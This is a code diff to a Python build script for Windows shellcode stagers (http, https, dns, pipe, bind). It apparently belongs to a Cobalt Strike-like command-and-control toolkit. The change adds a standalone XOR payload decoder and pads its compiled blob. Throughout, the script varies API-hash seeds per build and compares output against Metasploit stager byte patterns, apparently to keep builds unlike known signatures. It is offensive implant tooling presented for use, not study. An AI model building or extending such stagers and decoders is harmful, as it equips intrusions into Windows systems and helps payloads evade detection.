@@ -8,6 +8,10 @@ the code out exactly as the team server takes the loader out of its object
 the result, and write <proto>.<arch>.s<seed>.bin plus a line in
 manifest.txt.
 
+And the decoder (xor.c, STANDALONE below) the same way on its own: the
+decoder of &encode("xor"), one per architecture, its blob padded with zeros
+to the byte its words begin at.
+
     x64:  58                 pop rax             the launcher's return address,
           48 83 E4 F0        and rsp, -16        the stack lined up for WinINet
           48 83 EC 30        sub rsp, 0x30       (the launcher's alignment is
@@ -67,9 +71,17 @@ TARGET = {"x64": "x86_64-windows-gnu", "x86": "x86-windows-gnu"}
 # have it (dns and pipe are x86 only, as the official stagers were)
 PROTOS = {"http": ("STG_PROTO_HTTP", "x64 x86"), "https": ("STG_PROTO_HTTPS", "x64 x86"),
           "dns": ("STG_PROTO_DNS", "x86"), "pipe": ("STG_PROTO_PIPE", "x86"),
-          "bind": ("STG_PROTO_BIND", "x64 x86")}
+          "bind": ("STG_PROTO_BIND", "x64 x86"), "xor": (None, "x64 x86")}
 # the file core.c includes for each protocol (https is http.c once more)
 SOURCE = {"http": "http.c", "https": "http.c", "dns": "dns.c", "pipe": "pipe.c", "bind": "bind.c"}
+# the protocols that are no part of core.c, compiled on their own: xor.c is
+# the decoder &encode("xor") puts in front of a payload (raw-first step 4c;
+# ArtifactBridge used to take it out of resources/xor.bin and xor64.bin).
+# Nothing to fetch and no API to find: the same prologue, the same rules, and
+# the stagers' wire format at a fixed byte of the code (STG_X_WIRE - every
+# decoder blob is padded with zeros to exactly that long). One seed: it has
+# no shapes to vary, so two seeds would be the same bytes but for a constant.
+STANDALONE = {"xor": "xor.c"}
 ENTRY = {"x64": ["stg_entry"], "x86": ["_stg_entry", "stg_entry", "_stg_entry@4"]}
 def prologue(arch, entry):
     """what stands in front of the code: a call to the entry at `entry`
@@ -130,6 +142,14 @@ def scan_limit():
     return int(m.group(1), 0) if m else None
 
 
+def xor_wire():
+    """STG_X_WIRE of xor.c: how many bytes behind the code's first byte the
+    decoder's words begin - the prologue plus that is how long every decoder
+    blob is made (zeros behind the code)"""
+    m = re.search(r"^#define\s+STG_X_WIRE\s+(0x[0-9A-Fa-f]+|\d+)", (HERE / "xor.c").read_text(encoding="utf-8"), re.M)
+    return int(m.group(1), 0) if m else None
+
+
 # the wall: what a stager's file may be long. 2048 until 2026-12-08, when
 # MSVC's bind.x64 came out at 2063-2131 bytes (run 47886179323; zig's clang
 # makes 1827-1891 of the same code) and the build was red on it. It is 2304
@@ -146,18 +166,18 @@ MSF = [bytes.fromhex("fc e8 89 00 00 00 60 89 e5 31 d2 64"),
 NAMES = [m.encode() for m in hashes.APIS] + [f.encode() for fs in hashes.APIS.values() for f in fs] + [b"kernel32", b"KERNEL32"]
 
 
-def compile_one(toolchain, zig, arch, work, seed, define):
+def compile_one(toolchain, zig, arch, work, seed, define, source="core.c"):
     obj = work / "core.obj"
     work_h = str(work)
+    defs = ["/DSTG_SEED=%d" % seed] + (["/D%s=1" % define] if define else [])
     if toolchain == "msvc":
-        cmd = ["cl", "/nologo", "/W3", "/O1", "/GS-", "/Zl", "/Gy-", "/c",
-               "/DSTG_SEED=%d" % seed, "/D%s=1" % define, "/I" + work_h,
-               "/Fo" + str(obj), "/Fa" + str(work / "core.asm"), str(HERE / "core.c")]
+        cmd = ["cl", "/nologo", "/W3", "/O1", "/GS-", "/Zl", "/Gy-", "/c"] + defs \
+            + ["/I" + work_h, "/Fo" + str(obj), "/Fa" + str(work / "core.asm"), str(HERE / source)]
     else:
         cmd = [str(zig), "cc", "-target", TARGET[arch], "-c", "-Os", "-fno-stack-protector",
-               "-fno-asynchronous-unwind-tables", "-fno-unwind-tables",
-               "-DSTG_SEED=%d" % seed, "-D%s=1" % define, "-I" + work_h,
-               "-o", str(obj), str(HERE / "core.c")]
+               "-fno-asynchronous-unwind-tables", "-fno-unwind-tables"] \
+            + [d.replace("/D", "-D", 1) for d in defs] \
+            + ["-I" + work_h, "-o", str(obj), str(HERE / source)]
     r = subprocess.run(cmd, cwd=str(HERE), capture_output=True, text=True, errors="replace")
     if r.returncode != 0 or not obj.exists():
         return None, "compile failed (%s):\n%s%s" % (toolchain, r.stdout[-3000:], r.stderr[-3000:])
@@ -235,7 +255,7 @@ def main():
     work = here / "_work"
     work.mkdir(parents=True, exist_ok=True)
     protos = a.protos or [p for p, (_d, archs) in PROTOS.items()
-                          if a.arch in archs and (HERE / SOURCE[p]).exists()]
+                          if a.arch in archs and (HERE / SOURCE.get(p, STANDALONE.get(p, ""))).exists()]
 
     # the head follows the code, so the entry's scan (stager.h, STG_SCAN) has
     # to reach past the wall - and it must not reach past the blob's first
@@ -249,6 +269,15 @@ def main():
         print("stager.h's STG_SCAN (%#x) against the wall of %d: it has to be at least the wall + 4 and at most 4096 - %d (the prologue)"
               % (scan, a.wall, front))
         return 1
+    if "xor" in protos:
+        # the decoder's wall is the place its words begin (xor.c, STG_X_WIRE): the code has to
+        # end in front of it, and a blob of exactly that many bytes that has nothing behind
+        # it reads its eight bytes of head inside the blob's first page
+        wire = xor_wire()
+        if wire is None or wire % 4 or wire < 64 or 2 * wire + front > 4096:
+            print("xor.c's STG_X_WIRE (%s): a multiple of 4, at least 64, and twice it plus the prologue (%d) at most 4096"
+                  % ("none" if wire is None else "%#x" % wire, front))
+            return 1
 
     blobs, bad, report = {}, 0, []
     for proto in protos:
@@ -258,7 +287,7 @@ def main():
             bad += 1
             continue
         made = {}
-        for seed in a.seeds:
+        for seed in ([0] if proto in STANDALONE else a.seeds):
             name = "%s.%s.s%d" % (proto, a.arch, seed)
             outs = []
             for attempt in (1, 2):
@@ -267,7 +296,7 @@ def main():
                     shutil.rmtree(str(w))
                 w.mkdir(parents=True)
                 open(str(w / "hashes.h"), "w", newline="\n").write(hashes.header(hashes.params(seed)))
-                obj, err = compile_one(a.toolchain, a.zig, a.arch, w, seed, define)
+                obj, err = compile_one(a.toolchain, a.zig, a.arch, w, seed, define, STANDALONE.get(proto, "core.c"))
                 if err:
                     report.append("%s: %s" % (name, err))
                     bad += 1
@@ -289,7 +318,15 @@ def main():
             shutil.rmtree(str(outs[1][3]))
             code = len(info["code"])
             notes = []
-            if len(blob) > a.wall:
+            if proto in STANDALONE:
+                # every decoder blob is as long as the prologue plus the place its words begin
+                # (xor.c counts from the code's first byte): zeros behind the code
+                full = len(prologue(a.arch, 0)) + wire
+                if len(blob) > full:
+                    report.append("%s: %d bytes, past the byte %d of the code the words begin at" % (name, len(blob), wire))
+                    bad += 1
+                blob = blob + b"\0" * (full - len(blob))
+            elif len(blob) > a.wall:
                 report.append("%s: %d bytes, over the wall of %d" % (name, len(blob), a.wall))
                 bad += 1
             for m in MSF:
